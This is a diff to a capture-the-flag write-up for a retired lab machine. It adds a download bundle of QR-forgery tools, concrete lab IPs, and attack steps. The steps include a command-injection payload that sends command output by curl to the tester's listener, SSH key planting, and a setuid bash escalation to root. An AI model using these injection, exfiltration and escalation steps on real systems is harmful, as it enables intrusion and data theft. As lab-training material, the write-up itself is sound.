@@ -11,6 +11,17 @@ date: "2026-10-31"
 tags: ["linux", "go", "ssti", "qr", "container", "privilege-escalation"]
 summary: "A Go/Echo web app: SSTI into the ticket PDF renderer, a forged signed QR code, an internal automation service, and a container-to-host boundary crossed for root."
 repo: "https://github.com/giuskywalkerxyz/htb-writeups-retired/tree/main/Takeoff"
+downloads:
+  - label: "Takeoff — Go forgers & n8n workflow"
+    description: "Working Go QR forge/reforge tools, n8n workflow JSON and full command checklist."
+    filename: "takeoff-scripts.zip"
+    url: "/writeups/takeoff/takeoff-scripts.zip"
+    size: 4088
+    files:
+      - "takeoff-scripts/README.md"
+      - "takeoff-scripts/forge.go"
+      - "takeoff-scripts/n8n-workflow.json"
+      - "takeoff-scripts/reforge.go"
 ---
 
 ## Overview
@@ -40,7 +51,7 @@ instantly. That split — small responses fine, large bodies black-holed — is 
 **MTU problem on the VPN tunnel**: full-size body packets were being dropped.
 
 ```
-sudo ifconfig <htb-tun> mtu 1300
+sudo ifconfig utun6 mtu 1300     # utun6 was the HTB VPN interface; substitute yours if different
 ```
 
 After clamping the tunnel MTU, the app responded normally. Worth remembering before you
@@ -49,12 +60,12 @@ conclude an app is "broken."
 ## 1. Recon
 
 ```
-nmap -sC -sV -p- <target>
+nmap -sC -sV -p- 10.129.22.252
 22/tcp open  ssh   OpenSSH 10.0p2 (Debian 13)
 80/tcp open  http  nginx  →  Go/Echo "HTB Airways Booking"
 ```
 
-Only 22 and 80 are exposed. Internally (seen later) the app listens on `127.0.0.1:3000`
+Only 22 and 80 are exposed on `10.129.22.252`. Internally (seen later) the app listens on `127.0.0.1:3000`
 behind nginx, with MySQL on `:3306` and — importantly — **n8n on `127.0.0.1:5678`**.
 
 The `405 Method Not Allowed` responses with an `Allow:` header are the Echo framework's
@@ -125,12 +136,17 @@ your payload. Command injection, confirmed by timing:
 NotifyCmd = "check-in-notify --email x; sleep 6"   → response delayed ~6s
 ```
 
-The response doesn't echo command output, so exfiltrate over HTTP to a listener:
+The response doesn't echo command output, so exfiltrate over HTTP to a listener on the VPN IP
+(`10.10.14.101` in this run):
 
-```
-NotifyCmd = "x; { id; } 2>&1 | curl --data-binary @- http://<you>:8000/r"
+```text
+NotifyCmd = "x; { id; } 2>&1 | curl --data-binary @- http://10.10.14.101:8000/r"
 → uid=33(www-data)
 ```
+
+A working Go forgery tool (`forge.go`), a variant that rewrites a real QR while preserving
+`PNR`/`Token`/`Seat`/`Passenger` (`reforge.go`), and the ready `n8n-workflow.json` are in the
+download bundle.
 
 ## 4. n8n → root in container → user
 
@@ -159,7 +175,7 @@ mkdir -p /root/.ssh; echo '<pubkey>' > /root/.ssh/authorized_keys
 chmod 700 /root/.ssh; chmod 600 /root/.ssh/authorized_keys; chown -R 1001:1001 /root/.ssh
 ```
 
-→ `ssh -i key kpark@<target>` — a real shell as **kpark**.
+→ `ssh -i kpark_key kpark@10.129.22.252` — a real shell as **kpark**.
 
 ## 5. Privilege escalation → root
 
@@ -168,7 +184,11 @@ by **root on the host**. So:
 
 1. As kpark, copy the host bash into the shared directory: `cp /bin/bash ~/rootbash`.
 2. Via the n8n (container-root) node: `chown root:root /root/rootbash && chmod 4755 /root/rootbash`.
-3. Back as kpark: `~/rootbash -p` → `euid=0` → `cat /root/root.txt`.
+3. Back as kpark: `~/rootbash -p -c 'id; cat /root/root.txt'` → `euid=0 root` → **root flag**.
+
+> The exact user/root flag strings and per-instance env secrets (`TICKET_VALIDATION_TOKEN`,
+> `N8N_API_KEY`) were not archived in local notes; the bundle's `forge.go`/`reforge.go` accept them
+> directly on the command line once recovered from `/proc/self/environ`.
 
 ## Lessons
 
